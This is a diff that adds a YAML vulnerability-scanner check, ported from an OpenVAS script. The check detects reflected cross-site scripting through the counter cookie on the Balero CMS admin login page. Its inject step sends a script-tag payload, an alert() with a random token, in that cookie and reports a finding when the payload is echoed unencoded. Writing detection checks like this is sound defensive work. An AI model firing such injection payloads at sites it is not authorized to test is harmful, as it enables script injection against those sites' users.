@@ -1,0 +1,107 @@
+# Balero CMS admin login counter cookie reflected cross-site scripting (no CVE)
+#
+# The login page of the Balero CMS administration area (/admin) prints the value of the counter cookie without
+# encoding it, so script text in the cookie is returned as markup.
+#
+# Detection (QoD 75, read-only), under the web root, /balerocms and /cms:
+#   1. The front page names the product (">Balero CMS<").
+#   2. A POST to <dir>/admin with a Cookie: counter=<script>alert("<random token>")</script> answers 200 with the
+#      login page (">Login<") and the script text unencoded. The token is random per run, so a static page cannot
+#      contain it.
+#
+# Ported from OpenVAS/Greenbone NASL 2015/gb_balero_cms_mul_vul.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.805365); improvement: random token instead of a fixed string.
+uid: f06b3a52-1d98-4e7c-a3b4-72c85e1d09fa
+name: "Balero CMS admin login counter cookie cross-site scripting"
+description: |
+  The login page of the Balero CMS administration area reflects the value of the counter cookie into the page without
+  encoding it, which allows script injection.
+
+  This check recognises Balero CMS from its front page under the web root, /balerocms and /cms, then posts a login
+  form to /admin with a counter cookie holding a script tag that calls alert() with a random token. The finding is
+  reported when the login page comes back with that script text unencoded. The request only reads.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [balero-cms, xss, cookie, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/search?q=balero+cms"
+  # OpenVAS/Greenbone NASL 2015/gb_balero_cms_mul_vul.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ tok: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-front
+    action: set_var
+    var_name: front
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/balerocms", "/cms"]
+
+  - id: init-xss
+    action: set_var
+    var_name: xss
+    var_value: {status: 0, body: ""}
+
+  - id: fetch-front
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: front
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(front.body) == "string" { front.body } else { "" };
+      #{ ok: front.status == 200 && stridx(b, ">Balero CMS<") >= 0 }
+    store_as: gt
+
+  - id: inject
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{dir}}/admin"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+      Cookie: "counter=<script>alert(\"{{g.tok}}\")</script>"
+    body: "usr=aqsd&pwd=asd&login=Log+In"
+    condition: "gt.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: xss
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(xss.body) == "string" { xss.body } else { "" };
+      #{ ok: gt.ok && xss.status == 200 && stridx(b, ">Login<") >= 0 && stridx(b, "<script>alert(\"" + g.tok + "\")</script>") >= 0 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Balero CMS admin login counter cookie cross-site scripting"
+        description: "The Balero CMS login page returned the counter cookie value as unencoded script text."
+        remediation: "Upgrade Balero CMS and encode the counter cookie before printing it."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{dir}}/admin with a script tag in the counter cookie returned it unencoded in the login page"
+      stop: true
